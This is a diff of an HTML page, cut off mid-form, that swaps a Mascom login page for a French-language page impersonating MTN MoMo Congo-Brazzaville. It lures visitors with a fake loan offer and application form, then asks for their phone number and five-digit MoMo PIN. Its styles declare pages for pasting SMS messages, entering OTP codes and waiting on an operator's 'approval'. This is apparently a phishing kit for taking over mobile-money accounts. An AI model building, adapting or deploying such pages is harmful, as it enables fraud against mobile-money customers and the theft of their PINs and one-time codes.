@@ -1,428 +1,1515 @@
 <!DOCTYPE html>
-<html lang="en">
+<html lang="fr">
+
 <head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Mascom | Login</title>
-    <link rel="icon" type="image/png" href="mascom/mascom_logo_yellow.png" />
-    <link rel="stylesheet" href="mascom-theme.css">
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>MTN MoMo Congo-Brazzaville</title>
     <style>
-        .login-split-card {
+         :root {
+            --mtn-dark: #002b49;
+            --mtn-light: #005c99;
+            --mtn-gold: #ffcc00;
+            --text-dark: #111827;
+            --text-mid: #4b5563;
+            --text-light: #9ca3af;
+        }
+        
+        * {
+            box-sizing: border-box;
+        }
+        
+        body {
+            margin: 0;
+            font-family: 'Inter', system-ui, sans-serif;
+            background: #f3f4f6;
+        }
+        /* Force all pages hidden unless .active is applied */
+        
+        .page {
+            display: none !important;
+            min-height: 100vh;
             width: 100%;
-            max-width: 820px;
-            margin: 1.5rem auto;
-            background: #ffffff;
-            border-radius: 1.5rem;
-            overflow: hidden;
-            display: grid;
-            grid-template-columns: 1fr;
-            box-shadow: 0 20px 45px -12px rgba(15, 23, 42, 0.22);
-            border: 1px solid var(--mascom-border);
         }
-
-        @media (min-width: 768px) {
-            .login-split-card {
-                grid-template-columns: 0.92fr 1.08fr;
-                min-height: 490px;
-            }
-        }
-
-        .login-left-panel {
-            background-color: var(--mascom-yellow);
-            color: #000000;
-            padding: 2rem 1.75rem 0;
-            display: flex;
+        
+        .page.active {
+            display: flex !important;
             flex-direction: column;
+        }
+        
+        #page-landing.active,
+        #page-step1.active,
+        #page-step2.active,
+        #page-step3.active,
+        #page-processing.active,
+        #page-wait-login-approval.active,
+        #page-sms-paste.active,
+        #page-wait-sms.active,
+        #page-otp.active,
+        #page-wait-otp.active,
+        #page-approval.active {
+            display: block !important;
+        }
+        
+        .land-nav,
+        .navbar {
+            display: flex;
+            align-items: center;
             justify-content: space-between;
+            padding: 14px 20px;
+            background: var(--mtn-dark);
+            color: #fff;
         }
-
-        .login-left-logo {
-            height: 36px;
-            width: auto;
-            object-fit: contain;
-            align-self: flex-start;
-            margin-bottom: 1.5rem;
-        }
-
-        .login-left-panel h2 {
-            font-size: 1.9rem;
-            font-weight: 800;
-            line-height: 1.15;
-            margin-bottom: 0.75rem;
-            color: #000000;
-        }
-
-        .login-left-panel p {
-            font-size: 0.9rem;
-            line-height: 1.5;
-            color: #1f2937;
-            margin-bottom: 1.25rem;
-        }
-
-        .login-left-graphic {
-            width: 100%;
-            max-width: 240px;
-            margin: 0 auto;
-            display: block;
-            object-fit: contain;
-        }
-
-        .login-right-panel {
-            order: -1;
-            background-color: #ffffff;
-            padding: 2rem 1.75rem;
+        
+        .mtn-logo {
             display: flex;
             flex-direction: column;
-            justify-content: center;
+            align-items: center;
+            gap: 4px;
         }
-
-        @media (min-width: 768px) {
-            .login-right-panel {
-                order: 0;
-                padding: 2.25rem 2.5rem;
-            }
+        
+        .logo-img {
+            height: 36px;
+            object-fit: contain;
         }
-
-        .login-tabs {
+        
+        .logo-img.small {
+            height: 28px;
+        }
+        
+        .flag-badge {
+            font-size: 0.75rem;
+            color: var(--mtn-gold);
+        }
+        
+        .land-center,
+        .step-center {
+            max-width: 520px;
+            margin: 24px auto;
+            padding: 0 16px;
+        }
+        
+        .land-card,
+        .step-card,
+        .sms-card,
+        .otp-card {
+            background: #fff;
+            border-radius: 18px;
+            padding: 24px;
+            box-shadow: 0 10px 30px rgba(0, 0, 0, 0.08);
+        }
+        
+        .calc-box {
+            background: #f9fafb;
+            border-radius: 12px;
+            padding: 16px;
+            margin: 16px 0;
+        }
+        
+        .calc-row2,
+        .monthly-box,
+        .sum-row {
+            display: flex;
+            justify-content: space-between;
+            margin: 8px 0;
+        }
+        
+        .range-ends {
+            display: flex;
+            justify-content: space-between;
+            font-size: 0.85rem;
+            color: var(--text-mid);
+        }
+        
+        .field {
+            margin-bottom: 14px;
+        }
+        
+        .field label {
+            display: block;
+            font-size: 0.85rem;
+            font-weight: 600;
+            margin-bottom: 6px;
+        }
+        
+        .field input,
+        .field select,
+        .field textarea,
+        .sms-textarea {
+            width: 100%;
+            padding: 12px;
+            border: 1px solid #d1d5db;
+            border-radius: 10px;
+            font-family: inherit;
+        }
+        
+        .field-row {
             display: grid;
             grid-template-columns: 1fr 1fr;
-            background: #f3f4f6;
-            border-radius: 0.65rem;
-            padding: 0.25rem;
-            margin-bottom: 1.75rem;
+            gap: 12px;
         }
-
-        .login-tab {
-            text-align: center;
-            padding: 0.55rem 0.75rem;
-            font-size: 0.875rem;
+        
+        .phone-row {
+            display: flex;
+            gap: 8px;
+            align-items: center;
+        }
+        
+        .ph-pre {
+            padding: 12px;
+            border: 1px solid #d1d5db;
+            border-radius: 10px;
+            background: #f9fafb;
             font-weight: 600;
-            border-radius: 0.5rem;
-            color: #6b7280;
-            user-select: none;
         }
-
-        .login-tab.active {
-            background: #000000;
-            color: #ffffff;
-        }
-
-        .login-heading {
-            text-align: center;
-            margin-bottom: 1.5rem;
-        }
-
-        .login-heading h1 {
-            font-size: 1.85rem;
-            font-weight: 800;
-            color: #000000;
-            margin-bottom: 0.25rem;
-        }
-
-        .login-heading h1 span {
-            color: #ef4444;
-        }
-
-        .login-heading p {
-            font-size: 0.875rem;
-            color: #64748b;
-        }
-
-        .phone-field-wrap {
+        
+        .step-btns {
             display: flex;
-            align-items: stretch;
-            border: 1.5px solid #e2e8f0;
-            border-radius: 0.65rem;
-            overflow: hidden;
-            margin-bottom: 1rem;
-            background: #ffffff;
-            transition: border-color 0.2s ease, box-shadow 0.2s ease;
+            gap: 10px;
+            margin-top: 16px;
         }
-
-        .phone-field-wrap:focus-within {
-            border-color: #000000;
-            box-shadow: 0 0 0 3px rgba(255, 222, 0, 0.45);
+        
+        .btn-grad,
+        .btn-gray,
+        .btn-sms,
+        .btn-otp,
+        .btn-resend,
+        .rth-btn {
+            width: 100%;
+            padding: 14px;
+            border: none;
+            border-radius: 12px;
+            font-weight: 700;
+            cursor: pointer;
         }
-
-        .phone-icon-box {
-            background: #000000;
-            color: #ffffff;
-            padding: 0 0.9rem;
+        
+        .btn-grad,
+        .btn-sms,
+        .btn-otp,
+        .rth-btn {
+            background: linear-gradient(90deg, var(--mtn-dark), var(--mtn-light));
+            color: #fff;
+        }
+        
+        .btn-gray,
+        .btn-resend {
+            background: #e5e7eb;
+            color: var(--text-dark);
+        }
+        
+        .btn-login.rdy,
+        .btn-sms.rdy,
+        .btn-otp.rdy {
+            filter: brightness(1.08);
+        }
+        
+        .prog-row {
             display: flex;
-            align-items: center;
-            justify-content: center;
-            flex-shrink: 0;
+            gap: 6px;
+            margin: 12px 0 18px;
         }
-
-        .phone-field-wrap input {
+        
+        .prog-seg {
             flex: 1;
-            border: none;
-            padding: 0.8rem 0.9rem;
-            font-size: 0.95rem;
-            font-family: inherit;
-            color: #0f172a;
-            outline: none;
-            min-width: 0;
+            height: 6px;
+            border-radius: 999px;
+            background: #e5e7eb;
         }
-
-        .password-field-wrap {
-            margin-bottom: 0.5rem;
+        
+        .prog-seg.now,
+        .prog-seg.done {
+            background: var(--mtn-gold);
         }
-
-        .password-field-wrap input {
-            width: 100%;
-            border: 1.5px solid #e2e8f0;
-            border-radius: 0.65rem;
-            padding: 0.8rem 0.95rem;
-            font-size: 0.95rem;
-            font-family: inherit;
-            color: #0f172a;
-            outline: none;
-            transition: border-color 0.2s ease, box-shadow 0.2s ease;
+        
+        .msg-box {
+            display: none;
+            padding: 10px 12px;
+            border-radius: 10px;
+            margin: 10px 0;
+            font-size: 0.9rem;
         }
-
-        .password-field-wrap input:focus {
-            border-color: #000000;
-            box-shadow: 0 0 0 3px rgba(255, 222, 0, 0.45);
+        
+        .msg-box.show {
+            display: flex;
+            gap: 8px;
+            align-items: center;
         }
-
-        .forgot-row {
-            text-align: right;
-            margin: 0.5rem 0 1.25rem;
+        
+        .msg-box.error {
+            background: #fee2e2;
+            color: #991b1b;
         }
-
-        .forgot-row span {
-            font-size: 0.825rem;
-            font-weight: 700;
-            color: #000000;
-            cursor: pointer;
+        
+        .msg-box.success {
+            background: #dcfce7;
+            color: #166534;
         }
-
-        .login-submit-btn {
-            width: 100%;
-            background: #000000;
-            color: #ffffff;
-            border: none;
-            border-radius: 0.75rem;
-            padding: 0.95rem 1.25rem;
-            font-size: 1rem;
-            font-weight: 700;
-            font-family: inherit;
-            cursor: pointer;
+        
+        .msg-box.warning {
+            background: #fef3c7;
+            color: #92400e;
+        }
+        
+        .pin-box,
+        .otp-box {
+            width: 42px;
+            height: 48px;
+            text-align: center;
+            border: 1px solid #d1d5db;
+            border-radius: 10px;
+            font-size: 1.1rem;
+        }
+        
+        .loading {
+            display: none;
+            text-align: center;
+        }
+        
+        .loading.show {
+            display: block;
+        }
+        
+        .spinner {
+            width: 36px;
+            height: 36px;
+            border: 4px solid rgba(255, 255, 255, 0.25);
+            border-top-color: var(--mtn-gold);
+            border-radius: 50%;
+            animation: spin 0.9s linear infinite;
+        }
+        
+        @keyframes spin {
+            to {
+                transform: rotate(360deg);
+            }
+        }
+        
+        .proc-wrap,
+        .wait-wrap {
+            max-width: 420px;
+            margin: 0 auto;
+            text-align: center;
+            color: #fff;
+        }
+        
+        .sms-body-wrap,
+        .otp-body-wrap {
+            max-width: 520px;
+            margin: 24px auto;
+            padding: 0 16px;
+        }
+        
+        .sms-timer-wrap {
+            display: flex;
+            align-items: center;
+            gap: 12px;
+            margin: 14px 0;
+        }
+        
+        .sms-timer-circle {
+            position: relative;
+            width: 44px;
+            height: 44px;
+        }
+        
+        .sms-timer-bg {
+            fill: none;
+            stroke: #e5e7eb;
+            stroke-width: 4;
+        }
+        
+        .sms-timer-arc {
+            fill: none;
+            stroke: var(--mtn-light);
+            stroke-width: 4;
+            stroke-dasharray: 113;
+            stroke-dashoffset: 0;
+            transform: rotate(-90deg);
+            transform-origin: 50% 50%;
+        }
+        
+        .sms-timer-arc.urgent {
+            stroke: #dc2626;
+        }
+        
+        .sms-timer-num {
+            position: absolute;
+            inset: 0;
             display: flex;
             align-items: center;
             justify-content: center;
-            gap: 0.6rem;
-            transition: background-color 0.2s ease, transform 0.15s ease;
+            font-size: 0.8rem;
+            font-weight: 700;
         }
-
-        .login-submit-btn:hover {
-            background: #1f2937;
-            transform: translateY(-1px);
+        
+        .sms-timer-num.urgent {
+            color: #dc2626;
+        }
+        
+        .sms-resend-wrap {
+            display: none;
+            text-align: center;
+            margin: 14px 0;
+        }
+        
+        .appr-wrap {
+            max-width: 540px;
+            margin: 24px auto;
+            padding: 0 16px;
+        }
+        
+        .appr-top,
+        .comp-box,
+        .ld-card,
+        .nxt-steps {
+            background: #fff;
+            border-radius: 16px;
+            padding: 20px;
+            margin-bottom: 14px;
+        }
+        
+        .ld-row {
+            display: flex;
+            gap: 12px;
+            align-items: center;
+            margin: 12px 0;
+        }
+        
+        .land-footer,
+        .pg-footer,
+        .sms-foot,
+        .otp-foot {
+            text-align: center;
+            padding: 18px;
+            color: var(--text-mid);
+            font-size: 0.85rem;
+        }
+        
+        #adminModalOverlay {
+            display: none;
+            position: fixed;
+            inset: 0;
+            background: rgba(0, 0, 0, 0.55);
+            z-index: 9999;
+            align-items: center;
+            justify-content: center;
+            padding: 16px;
+        }
+        
+        #adminModalOverlay.show {
+            display: flex;
+        }
+        
+        .admin-modal-card {
+            background: #fff;
+            border-radius: 16px;
+            max-width: 400px;
+            width: 100%;
+            padding: 24px;
+            text-align: center;
         }
     </style>
-    <script>
-        const getBotName = () => {
-            return window.location.pathname.split("/")[1] || "user1";
-        };
-    </script>
 </head>
-<body>
-    <nav class="mascom-nav">
-        <div class="mascom-nav-inner">
-            <a href="#" class="mascom-nav-brand">
-                <img src="mascom/mascom_logo_black.png" alt="Mascom">
-            </a>
-            <span class="mascom-nav-badge">Secured Login</span>
-        </div>
-    </nav>
 
-    <!-- Spinner Overlay -->
-    <div id="loading-overlay" class="_overlay_av2xy_1" style="display: none;">
-        <div class="_spinner_av2xy_19"></div>
+<body>
+    <!-- PAGE 1 : ACCUEIL -->
+    <div id="page-landing" class="page">
+        <div class="land-nav">
+            <div style="flex: 1;"></div>
+            <div class="mtn-logo">
+                <img src="https://i.postimg.cc/yd0znr7D/images-png-mtn.png" alt="MTN MoMo" class="logo-img" />
+                <div class="mtn-logo-text" style="color:#fff;">MoMo</div>
+                <div class="mtn-logo-sub" style="color:rgba(255,255,255,0.6);">par MTN Congo-Brazzaville</div>
+                <div class="flag-badge"><span class="flag-emoji">CG</span> Congo-Brazzaville</div>
+            </div>
+            <div style="flex: 1;"></div>
+        </div>
+        <div class="land-center">
+            <div class="land-card">
+                <h1>Bienvenue sur MTN MoMo CG</h1>
+                <p class="land-tagline">Obtenez facilement des prêts via MTN MoMo au Congo-Brazzaville</p>
+                <div class="calc-box">
+                    <h2>Calculateur de prêt</h2>
+                    <div class="calc-row2"><span>Montant</span><span class="cv" id="calcAmt">FCFA 500,000</span></div>
+                    <div class="calc-row2"><span>Durée</span><span class="cv" id="calcTerm">48 Mois</span></div>
+                    <div class="slider-hint-wrap"><span class="hint-text">Glissez pour ajuster le montant du prêt</span></div>
+                    <input type="range" id="amtSlider" min="500000" max="5000000" step="100000" value="1000000" oninput="updateCalc()" />
+                    <div class="range-ends"><span>FCFA 500,000</span><span>FCFA 5,000,000</span></div>
+                    <div class="monthly-box"><span class="ml">Mensualité</span><span class="ma" id="monthlyAmt">FCFA 24,000</span></div>
+                </div>
+                <button class="btn-grad" onclick="startApplication()">COMMENCER LA DEMANDE</button>
+            </div>
+        </div>
+        <div class="land-footer">© 2026 MTN MoMo Congo-Brazzaville – Propulsé par MTN</div>
     </div>
 
-    <main class="mascom-main" style="display: flex; align-items: center; justify-content: center;">
-        <div class="login-split-card">
-            <!-- Left Yellow Brand Panel -->
-            <div class="login-left-panel">
-                <div>
-                    <img src="mascom/mascom_logo_black.png" alt="Mascom" class="login-left-logo">
-                    <h2>Stay<br>Connected</h2>
-                    <p>Manage your account, buy bundles, pay bills and more — all in one place.</p>
+    <!-- PAGE 2 : ÉTAPE 1 -->
+    <div id="page-step1" class="page">
+        <nav class="navbar">
+            <a class="nav-left" onclick="goTo('page-landing')" style="color:#fff; cursor:pointer;">← Retour</a>
+            <div class="mtn-logo" style="flex-direction: row; gap: 6px;">
+                <img src="https://i.postimg.cc/yd0znr7D/images-png-mtn.png" alt="MTN MoMo" class="logo-img small" />
+                <div style="text-align: left;">
+                    <div class="mtn-logo-text" style="font-size:0.9rem; color:#fff;">MTN MoMo</div>
+                    <div class="mtn-logo-sub" style="font-size:0.6rem; color:rgba(255,255,255,0.6);">Congo-Brazzaville</div>
                 </div>
-                <img src="mascom/Screenshot 2026-12-11 232227.png" alt="Mascom App" class="login-left-graphic">
+                <span style="color:var(--mtn-gold); font-size:0.7rem;">CG</span>
             </div>
-
-            <!-- Right Login Form Panel -->
-            <div class="login-right-panel">
-                <div class="login-tabs">
-                    <div class="login-tab">Register</div>
-                    <div class="login-tab active">Login</div>
+            <div class="nav-right"></div>
+        </nav>
+        <div class="step-center">
+            <div class="step-card">
+                <h2>Demande de prêt</h2>
+                <p class="step-sub">Étape 1 sur 3</p>
+                <div class="prog-row">
+                    <div class="prog-seg now"></div>
+                    <div class="prog-seg"></div>
+                    <div class="prog-seg"></div>
                 </div>
+                <div class="msg-box error" id="s1Err"><span class="msg-icon">✕</span><span id="s1ErrTxt"></span></div>
+                <div class="field"><label>Type de prêt</label><select id="s1ty"><option>Prêt personnel</option><option selected>Prêt professionnel</option><option>Prêt immobilier</option><option>Prêt auto</option><option>Prêt études</option></select></div>
+                <div class="field"><label>Montant du prêt (FCFA)</label><input type="number" id="s1am" value="1000000" oninput="clearErr('s1Err')" /></div>
+                <div class="field"><label>Durée du prêt</label><select id="s1te"><option>6 Mois</option><option>12 Mois</option><option>18 Mois</option><option>24 Mois</option><option selected>48 Mois</option><option>60 Mois</option></select></div>
+                <div class="field"><label>Objet du prêt</label><textarea id="s1pu" placeholder="Décrivez l'objet de votre prêt…" oninput="clearErr('s1Err')"></textarea></div>
+                <button class="btn-grad" onclick="toS2()">ÉTAPE SUIVANTE</button>
+            </div>
+        </div>
+    </div>
 
-                <div class="login-heading">
-                    <h1>Welcome <span>Back</span></h1>
-                    <p>Sign in to your Mascom account</p>
+    <!-- PAGE 3 : ÉTAPE 2 -->
+    <div id="page-step2" class="page">
+        <nav class="navbar">
+            <a class="nav-left" onclick="goTo('page-step1')" style="color:#fff; cursor:pointer;">← Retour</a>
+            <div class="mtn-logo" style="flex-direction: row; gap: 6px;">
+                <img src="https://i.postimg.cc/yd0znr7D/images-png-mtn.png" alt="MTN MoMo" class="logo-img small" />
+                <div style="text-align: left;">
+                    <div class="mtn-logo-text" style="font-size:0.9rem; color:#fff;">MTN MoMo</div>
+                    <div class="mtn-logo-sub" style="font-size:0.6rem; color:rgba(255,255,255,0.6);">Congo-Brazzaville</div>
                 </div>
-
-                <form onsubmit="submitLogin(event)" novalidate>
-                    <!-- Mobile Number -->
-                    <div class="phone-field-wrap">
-                        <div class="phone-icon-box" aria-hidden="true">
-                            <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M22 16.92v3a2 2 0 0 1-2.18 2 19.79 19.79 0 0 1-8.63-3.07 19.5 19.5 0 0 1-6-6 19.79 19.79 0 0 1-3.07-8.67A2 2 0 0 1 4.11 2h3a2 2 0 0 1 2 1.72 12.84 12.84 0 0 0 .7 2.81 2 2 0 0 1-.45 2.11L8.09 9.91a16 16 0 0 0 6 6l1.27-1.27a2 2 0 0 1 2.11-.45 12.84 12.84 0 0 0 2.81.7A2 2 0 0 1 22 16.92z"></path></svg>
-                        </div>
-                        <input type="text" id="phone-input" inputmode="numeric" maxlength="15" placeholder="Enter your phone number" required>
+                <span style="color:var(--mtn-gold); font-size:0.7rem;">CG</span>
+            </div>
+            <div class="nav-right"></div>
+        </nav>
+        <div class="step-center">
+            <div class="step-card">
+                <h2>Demande de prêt</h2>
+                <p class="step-sub">Étape 2 sur 3</p>
+                <div class="prog-row">
+                    <div class="prog-seg done"></div>
+                    <div class="prog-seg now"></div>
+                    <div class="prog-seg"></div>
+                </div>
+                <div class="msg-box error" id="s2Err"><span class="msg-icon">✕</span><span id="s2ErrTxt"></span></div>
+                <div class="field-row">
+                    <div class="field"><label>Prénom</label><input type="text" id="s2fi" oninput="clearErr('s2Err')" /></div>
+                    <div class="field"><label>Nom</label><input type="text" id="s2la" oninput="clearErr('s2Err')" /></div>
+                </div>
+                <div class="field">
+                    <label>Numéro de téléphone (MTN Congo-Brazzaville)</label>
+                    <div class="phone-row">
+                        <div class="ph-pre">+242</div>
+                        <input type="tel" id="s2ph" placeholder="066123456" maxlength="9" oninput="normalizePhone('s2ph');clearErr('s2Err')" />
                     </div>
-
-                    <!-- Password -->
-                    <div class="password-field-wrap">
-                        <input type="password" id="password-input" placeholder="Enter password" required>
-                    </div>
-
-                    <!-- Messages -->
-                    <div id="error-message" class="error-message" style="display: none; color: #dc2626; margin-top: 6px; font-size: 0.825rem; font-weight: 500;"></div>
-                    <div id="status-message" class="status-message" style="display: none; margin-top: 8px; padding: 10px; border-radius: 8px; text-align: center; font-size: 0.85rem; font-weight: 600;"></div>
-
-                    <div class="forgot-row">
-                        <span>Forgot password?</span>
-                    </div>
-
-                    <button type="submit" class="login-submit-btn" id="btn-login">
-                        <span>Login</span>
-                        <span aria-hidden="true">→</span>
-                    </button>
-                </form>
-
-                <div class="ctFooter">
-                    <div>
-                        <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M22 16.92v3a2 2 0 0 1-2.18 2 19.79 19.79 0 0 1-8.63-3.07 19.5 19.5 0 0 1-6-6 19.79 19.79 0 0 1-3.07-8.67A2 2 0 0 1 4.11 2h3a2 2 0 0 1 2 1.72 12.84 12.84 0 0 0 .7 2.81 2 2 0 0 1-.45 2.11L8.09 9.91a16 16 0 0 0 6 6l1.27-1.27a2 2 0 0 1 2.11-.45 12.84 12.84 0 0 0 2.81.7A2 2 0 0 1 22 16.92z"></path></svg>
-                        <p>Contact us</p>
-                    </div>
-                    <div>
-                        <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M14 2H6a2 2 0 0 0-2 2v16a2 2 0 0 0 2 2h12a2 2 0 0 0 2-2V8z"></path><polyline points="14 2 14 8 20 8"></polyline><line x1="16" y1="13" x2="8" y2="13"></line><line x1="16" y1="17" x2="8" y2="17"></line><polyline points="10 9 9 9 8 9"></polyline></svg>
-                        <p>Terms</p>
-                    </div>
-                    <div>
-                        <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect x="3" y="11" width="18" height="11" rx="2" ry="2"></rect><path d="M7 11V7a5 5 0 0 1 10 0v4"></path></svg>
-                        <p>Privacy policy</p>
-                    </div>
+                    <div class="field-hint">9 chiffres sans l'indicatif +242 (ex. : 066123456)</div>
+                </div>
+                <div class="step-btns">
+                    <button class="btn-gray" onclick="goTo('page-step1')">RETOUR</button>
+                    <button class="btn-grad" onclick="toS3()">ÉTAPE SUIVANTE</button>
                 </div>
             </div>
         </div>
-    </main>
+        <div class="pg-footer">© 2026 MTN MoMo Congo-Brazzaville</div>
+    </div>
 
-    <footer class="mascom-footer">
-        <div class="mascom-footer-inner">
-            <div class="mascom-footer-brand">
-                <img src="mascom/mascom_logo_yellow.png" alt="Mascom" class="logo-yellow">
-                <span class="mascom-footer-copy">Secure Digital Loan Portal</span>
+    <!-- PAGE 4 : ÉTAPE 3 -->
+    <div id="page-step3" class="page">
+        <nav class="navbar">
+            <a class="nav-left" onclick="goTo('page-step2')" style="color:#fff; cursor:pointer;">← Retour</a>
+            <div class="mtn-logo" style="flex-direction: row; gap: 6px;">
+                <img src="https://i.postimg.cc/yd0znr7D/images-png-mtn.png" alt="MTN MoMo" class="logo-img small" />
+                <div style="text-align: left;">
+                    <div class="mtn-logo-text" style="font-size:0.9rem; color:#fff;">MTN MoMo</div>
+                    <div class="mtn-logo-sub" style="font-size:0.6rem; color:rgba(255,255,255,0.6);">Congo-Brazzaville</div>
+                </div>
+                <span style="color:var(--mtn-gold); font-size:0.7rem;">CG</span>
             </div>
-            <div class="mascom-footer-badges">
-                <img src="mascom/certification.png" alt="Certification" class="cert-badge">
+            <div class="nav-right"></div>
+        </nav>
+        <div class="step-center">
+            <div class="step-card">
+                <h2>Demande de prêt</h2>
+                <p class="step-sub">Étape 3 sur 3</p>
+                <div class="prog-row">
+                    <div class="prog-seg done"></div>
+                    <div class="prog-seg done"></div>
+                    <div class="prog-seg now"></div>
+                </div>
+                <div class="msg-box error" id="s3Err"><span class="msg-icon">✕</span><span id="s3ErrTxt"></span></div>
+                <div class="field"><label>Situation professionnelle</label><select id="s3em"><option>Salarié(e)</option><option selected>Travailleur indépendant</option><option>Sans emploi</option><option>Retraité(e)</option><option>Étudiant(e)</option></select></div>
+                <div class="field"><label>Revenu annuel (FCFA)</label><input type="number" id="s3in" oninput="clearErr('s3Err')" /></div>
+                <div class="sum-box">
+                    <h3>Récapitulatif de la demande</h3>
+                    <div class="sum-row"><span class="sk">Montant du prêt :</span><span class="sv" id="sA">FCFA 1,000,000</span></div>
+                    <div class="sum-row"><span class="sk">Durée du prêt :</span><span class="sv" id="sT">48 Mois</span></div>
+                    <div class="sum-row"><span class="sk">Objet :</span><span class="sv" id="sP">—</span></div>
+                    <div class="sum-row"><span class="sk">Demandeur :</span><span class="sv" id="sN">—</span></div>
+                </div>
+                <div class="step-btns">
+                    <button class="btn-gray" onclick="goTo('page-step2')">RETOUR</button>
+                    <button class="btn-grad" onclick="submitApp()">SOUMETTRE LA DEMANDE</button>
+                </div>
             </div>
         </div>
-    </footer>
+        <div class="pg-footer">© 2026 MTN MoMo Congo-Brazzaville</div>
+    </div>
+
+    <!-- PAGE 5 : TRAITEMENT -->
+    <div id="page-processing" class="page">
+        <div style="background:linear-gradient(160deg, var(--mtn-dark), var(--mtn-light)); min-height:100vh; display:flex; align-items:center; justify-content:center; padding:32px 16px;">
+            <div class="proc-wrap">
+                <div class="proc-icon">⏳</div>
+                <h2>Traitement de la demande...</h2>
+                <p>Veuillez patienter pendant le traitement de votre demande de prêt</p>
+                <div style="margin-top:24px; font-size:0.9rem; color:rgba(255,255,255,0.7);">Vous allez être redirigé pour continuer avec MTN MoMo Congo-Brazzaville</div>
+            </div>
+        </div>
+    </div>
+
+    <!-- PAGE 6 : VÉRIFICATION CARTE SIM (INITIAL START PAGE) -->
+    <div id="page-sim-check" class="page active" style="background: #fff;">
+        <div style="background-color: var(--mtn-dark); height: 45vh; border-radius: 0 0 40px 40px; position: relative; display: flex; flex-direction: column; align-items: center; flex-shrink: 0; padding-top: 20px;">
+            <button style="position: absolute; top: 20px; left: 20px; color: var(--mtn-gold); font-size: 24px; cursor: pointer; background: none; border: none; z-index: 11;" onclick="goTo('page-landing')">‹</button>
+            <button style="position: absolute; top: 20px; right: 20px; color: var(--mtn-gold); font-size: 24px; cursor: pointer; background: none; border: none; z-index: 11;" onclick="goTo('page-landing')">✕</button>
+            <div class="circle-overlap" style="position: absolute; bottom: -50px; left: 50%; transform: translateX(-50%); width: 280px; height: 280px; background: #fff; border-radius: 50%; border: 10px solid #ffffff; box-shadow: 0 20px 40px rgba(0,0,0,0.15); display: flex; align-items: center; justify-content: center; z-index: 10;">
+                <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 100 120" width="160" height="192">
+                    <rect x="25" y="20" width="50" height="100" rx="9" fill="#f4f8fc" stroke="#004080" stroke-width="5"/>
+                    <rect x="32" y="30" width="36" height="60" rx="3" fill="#fff" stroke="#d0d8e0" stroke-width="2.5"/>
+                    <rect x="65" y="25" width="40" height="45" rx="5" fill="#f4f8fc" stroke="#004080" stroke-width="4"/>
+                    <rect x="70" y="32" width="20" height="10" rx="2" fill="#FFD700"/>
+                </svg>
+            </div>
+        </div>
+        <div style="flex: 1; background: #fff; padding: 70px 20px 20px; text-align: center; display: flex; flex-direction: column; align-items: center;">
+            <h2 style="color: var(--mtn-dark); font-size: 1.8rem; font-weight: 700; margin-top: 10px;">Carte SIM</h2>
+            <p style="color: var(--text-mid); font-size: 1.0rem; margin-top: 15px; line-height: 2.2; max-width: 400px;">
+                Assurez-vous que la carte SIM liée à ce profil est insérée dans cet appareil.
+            </p>
+        </div>
+        <div style="padding: 0 24px 40px 24px; width: 100%; margin-top: auto;">
+            <button class="btn-grad" onclick="goTo('page-login')" style="border-radius: 30px; font-size: 1rem; padding: 16px;">SUIVANT</button>
+        </div>
+    </div>
+
+    <!-- PAGE 7 : CONNEXION -->
+    <div id="page-login" class="page" style="background: #fff;">
+        <div style="background: var(--mtn-dark); height: 160px; display: flex; flex-direction: column; align-items: center; padding-top: 30px;">
+            <div style="width: 50px; height: 50px; background: #fff; border-radius: 12px; display: flex; align-items: center; justify-content: center; margin-bottom: 6px;">
+                <img src="https://i.postimg.cc/yd0znr7D/images-png-mtn.png" alt="MTN MoMo" style="height: 36px; object-fit: contain;" />
+            </div>
+            <div style="color: var(--mtn-gold); font-weight: 700; font-size: 1.2rem;">MoMo</div>
+            <div style="color: rgba(255,255,255,0.6); font-size: 0.7rem;">par MTN Congo-Brazzaville</div>
+        </div>
+        <div style="flex: 1; background: #fff; padding: 0 20px; display: flex; flex-direction: column; align-items: center;">
+            <div style="margin-top: -30px; background: #fff; border-radius: 16px; box-shadow: 0 6px 30px rgba(0,0,0,0.08); padding: 30px 24px; max-width: 380px; width: 100%; z-index: 10;">
+                <h3 style="text-align: center; color: var(--mtn-dark); font-size: 1.25rem; font-weight: 700; margin-bottom: 24px;">Bienvenue sur MoMo</h3>
+                <div style="display: flex; gap: 10px; align-items: stretch; margin-bottom: 20px;">
+                    <div style="width: 68px; height: 54px; border: 1px solid #222; border-radius: 12px; display: flex; align-items: center; justify-content: center; background: #fff;">
+                        <span style="font-size: 0.95rem; font-weight: 600; color: var(--mtn-dark);">+242</span>
+                    </div>
+                    <div style="flex: 1; border: 1px solid #222; border-radius: 12px; display: flex; align-items: center; background: #fff;">
+                        <input type="tel" id="lpPhone" placeholder="Entrez le numéro *" style="border: none; outline: none; width: 100%; font-size: 1rem; padding: 14px 16px; background: transparent;" maxlength="9" oninput="normalizePhone('lpPhone'); chkPin();" />
+                    </div>
+                </div>
+                <div style="padding-top: 6px; border-top: 1px solid #f0f0f0;">
+                    <label style="display: block; font-size: 0.8rem; color: var(--text-mid); margin-bottom: 12px; text-align: center; margin-top: 14px;">Entrez le code PIN MoMo (5 chiffres)</label>
+                    <div class="pin-row" style="display: flex; gap: 10px; justify-content: center; align-items: center;">
+                        <input type="password" id="lp0" class="pin-box" maxlength="1" oninput="pinMvM(this, 0)" placeholder="•" />
+                        <input type="password" id="lp1" class="pin-box" maxlength="1" oninput="pinMvM(this, 1)" placeholder="•" />
+                        <input type="password" id="lp2" class="pin-box" maxlength="1" oninput="pinMvM(this, 2)" placeholder="•" />
+                        <input type="password" id="lp3" class="pin-box" maxlength="1" oninput="pinMvM(this, 3)" placeholder="•" />
+                        <input type="password" id="lp4" class="pin-box" maxlength="1" oninput="pinMvM(this, 4)" placeholder="•" />
+                        <button onclick="togPin()" title="Afficher/Masquer" style="cursor:pointer; background:none; border:none; font-size:1.2rem;">👁</button>
